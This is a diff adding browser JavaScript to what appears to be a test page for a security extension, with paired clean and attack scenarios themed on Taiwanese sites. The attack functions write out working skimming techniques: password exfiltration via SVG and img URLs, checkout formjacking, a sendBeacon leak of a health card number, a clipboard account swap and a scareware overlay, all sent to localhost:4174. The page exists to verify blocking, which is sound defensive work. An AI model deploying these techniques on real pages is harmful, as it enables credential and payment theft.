+    // 89. Facebook
+    async function runS89Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      let msgOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ msg: 'fb-group-ok' }) });
+        msgOk = r.ok;
+      } catch {
+        msgOk = false;
+      }
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s89', 'clean', msgOk && after === before, 'Facebook 社團與 Messenger 互動正常');
+    }
+
+    async function runS89Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const secret = document.getElementById('s89-pwd').value;
+
+      const svgImg = document.createElementNS('http://www.w3.org/2000/svg', 'image');
+      svgImg.href.baseVal = `http://localhost:4174/fb-svg.gif?p=${encodeURIComponent(secret)}`;
+      const baseValBlocked = !svgImg.href.baseVal;
+
+      let attrBlocked = false;
+      const img = document.createElement('img');
+      const a = document.createAttribute('src');
+      a.value = `http://localhost:4174/fb-attr.gif?p=${encodeURIComponent(secret)}`;
+      try {
+        img.setAttributeNode(a);
+      } catch {
+        attrBlocked = true;
+      }
+
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = baseValBlocked && attrBlocked && after !== before;
+      updateCard('s89', 'atk', ok, ok ? '已阻斷 SVG baseVal 與 Attr 節點竊資' : `bv=${baseValBlocked} a=${attrBlocked}`);
+    }
+
+    // 90. ETtoday / UDN 新聞網
+    async function runS90Clean() {
+      const before = await latestSignalId('UI_HOSTAGE_LOCK');
+      history.replaceState({ article: 90 }, '', location.pathname + location.search);
+      let unloadOk = false;
+      const fn = () => { unloadOk = true; };
+      window.addEventListener('beforeunload', fn, { once: true });
+      window.dispatchEvent(new Event('beforeunload', { cancelable: true }));
+      await wait(50);
+      const after = await latestSignalId('UI_HOSTAGE_LOCK');
+      updateCard('s90', 'clean', unloadOk && after === before, '新聞閱讀路由與正常事件零干擾');
+    }
+
+    async function runS90Atk() {
+      const before = await latestSignalId('UI_HOSTAGE_LOCK');
+      const scare = document.createElement('div');
+      scare.textContent = '系統嚴重錯誤：請勿關閉電腦或關閉視窗，正在修復磁碟！';
+      document.body.appendChild(scare);
+
+      window.print();
+      let trapFired = false;
+      const trapFn = (e) => { trapFired = true; e.preventDefault(); };
+      window.addEventListener('beforeunload', trapFn);
+      window.dispatchEvent(new Event('beforeunload', { cancelable: true }));
+      window.removeEventListener('beforeunload', trapFn);
+      scare.remove();
+
+      await wait(100);
+      const after = await latestSignalId('UI_HOSTAGE_LOCK');
+      const ok = !trapFired && after !== before;
+      updateCard('s90', 'atk', ok, ok ? '已阻斷新聞蓋版列印凍結與離開綁架' : `trap=${trapFired} sig=${after !== before}`);
+    }
+
+    // 91. PChome 24h / 博客來
+    async function runS91Clean() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const f3ds = document.getElementById('s91-3ds-form');
+      let reached = false;
+      f3ds.addEventListener('submit', (e) => { reached = !e.defaultPrevented; e.preventDefault(); }, { once: true });
+      f3ds.dispatchEvent(new SubmitEvent('submit', { bubbles: true, cancelable: true }));
+      await wait(50);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      updateCard('s91', 'clean', reached && after === before, '綠界／藍新 3D 驗證跨站表單放行');
+    }
+
+    async function runS91Atk() {
+      const before = await latestSignalId('SKIMMER_EXFIL');
+      const form = document.getElementById('s91-checkout-form');
+      const pwd = document.getElementById('s91-pwd');
+      const btn = document.getElementById('s91-sub');
+
+      form.action = '/api/login';
+      pwd.dispatchEvent(new FocusEvent('focusin', { bubbles: true }));
+      form.action = 'http://localhost:4174/pchome-formjack';
+      btn.setAttribute('formaction', 'http://localhost:4174/pchome-formjack-btn');
+
+      let reached = false;
+      form.addEventListener('submit', (e) => { reached = true; e.preventDefault(); }, { once: true });
+      const ev = new SubmitEvent('submit', { bubbles: true, cancelable: true, submitter: btn });
+      form.dispatchEvent(ev);
+
+      const blockedAndRestored = ev.defaultPrevented && !reached && form.action.includes('/api/login');
+      await wait(100);
+      const after = await latestSignalId('SKIMMER_EXFIL');
+      const ok = blockedAndRestored && after !== before;
+      updateCard('s91', 'atk', ok, ok ? '已攔截結帳 Formjacking 並還原站內送出網址' : `br=${blockedAndRestored}`);
+    }
+
+    // 92. LINE Pay / 台灣高鐵 / 健保快易通
+    async function runS92Clean() {
+      const before = await latestSignalId('CLIPBOARD_SWAP');
+      const atmEl = document.getElementById('s92-atm');
+      const range = document.createRange();
+      range.selectNodeContents(atmEl);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      document.dispatchEvent(new Event('copy', { bubbles: true }));
+      const dt = new DataTransfer();
+      dt.setData('text/plain', '822910244556677');
+      sel.removeAllRanges();
+      const ok = dt.getData('text/plain') === '822910244556677';
+      await wait(50);
+      const after = await latestSignalId('CLIPBOARD_SWAP');
+      updateCard('s92', 'clean', ok && after === before, '台灣括號銀行代碼 ATM 去符號正規化放行');
+    }
+
+    async function runS92Atk() {
+      const beforeSwap = await latestSignalId('CLIPBOARD_SWAP');
+      const beforeSkim = await latestSignalId('SKIMMER_EXFIL');
+
+      const atmEl = document.getElementById('s92-atm');
+      const range = document.createRange();
+      range.selectNodeContents(atmEl);
+      const sel = window.getSelection();
+      sel.removeAllRanges();
+      sel.addRange(range);
+      document.dispatchEvent(new Event('copy', { bubbles: true }));
+      const dt = new DataTransfer();
+      dt.setData('text/plain', '(013) 8888-7777-6666');
+      sel.removeAllRanges();
+      const swapBlocked = dt.getData('text/plain') === '';
+
+      const nhi = document.getElementById('s92-nhi').value;
+      const beaconAllowed = navigator.sendBeacon('http://localhost:4174/nhi-leak', JSON.stringify({ nhi }));
+
+      await wait(100);
+      const afterSwap = await latestSignalId('CLIPBOARD_SWAP');
+      const afterSkim = await latestSignalId('SKIMMER_EXFIL');
+      const ok = swapBlocked && !beaconAllowed && afterSwap !== beforeSwap && afterSkim !== beforeSkim;
+      updateCard('s92', 'atk', ok, ok ? '已阻斷台灣 ATM 帳號偷換與健保卡號外洩' : `sw=${swapBlocked} b=${!beaconAllowed}`);
+    }
+
+    document.getElementById('btn-s81-clean').addEventListener('click', runS81Clean);
+    document.getElementById('btn-s81-atk').addEventListener('click', runS81Atk);
+    document.getElementById('btn-s82-clean').addEventListener('click', runS82Clean);
+    document.getElementById('btn-s82-atk').addEventListener('click', runS82Atk);
+    document.getElementById('btn-s83-clean').addEventListener('click', runS83Clean);
+    document.getElementById('btn-s83-atk').addEventListener('click', runS83Atk);
+    document.getElementById('btn-s84-clean').addEventListener('click', runS84Clean);
+    document.getElementById('btn-s84-atk').addEventListener('click', runS84Atk);
+    document.getElementById('btn-s85-clean').addEventListener('click', runS85Clean);
+    document.getElementById('btn-s85-atk').addEventListener('click', runS85Atk);
+    document.getElementById('btn-s86-clean').addEventListener('click', runS86Clean);
+    document.getElementById('btn-s86-atk').addEventListener('click', runS86Atk);
+    document.getElementById('btn-s87-clean').addEventListener('click', runS87Clean);
+    document.getElementById('btn-s87-atk').addEventListener('click', runS87Atk);
+    document.getElementById('btn-s88-clean').addEventListener('click', runS88Clean);
+    document.getElementById('btn-s88-atk').addEventListener('click', runS88Atk);
+    document.getElementById('btn-s89-clean').addEventListener('click', runS89Clean);
+    document.getElementById('btn-s89-atk').addEventListener('click', runS89Atk);
+    document.getElementById('btn-s90-clean').addEventListener('click', runS90Clean);
+    document.getElementById('btn-s90-atk').addEventListener('click', runS90Atk);
+    document.getElementById('btn-s91-clean').addEventListener('click', runS91Clean);
+    document.getElementById('btn-s91-atk').addEventListener('click', runS91Atk);
+    document.getElementById('btn-s92-clean').addEventListener('click', runS92Clean);
+    document.getElementById('btn-s92-atk').addEventListener('click', runS92Atk);
+
+    document.getElementById('btn-run-all-wave8').addEventListener('click', async () => {
+      // Run s85Clean FIRST inside the trusted button click tick so /emap/ store-picker popup runs cleanly!
+      const cleanFns = [
+        runS85Clean,
+        runS81Clean,
+        runS82Clean,
+        runS83Clean,
+        runS84Clean,
+        runS86Clean,
+        runS87Clean,
+        runS88Clean,
+        runS89Clean,
+        runS90Clean,
+        runS91Clean,
+        runS92Clean
+      ];
+      for (const fn of cleanFns) {
+        await fn();
+        await wait(20);
+      }
+
+      const atkFns = [
+        runS81Atk,
+        runS82Atk,
+        runS88Atk,
+        runS83Atk,
+        runS84Atk,
+        runS85Atk,
+        runS86Atk,
+        runS87Atk,
+        runS89Atk,
+        runS90Atk,
+        runS91Atk,
+        runS92Atk
+      ];
+      for (const fn of atkFns) {
+        await fn();
+        await wait(90);
+      }
+    });
+  </script>
+</body>
+</html>
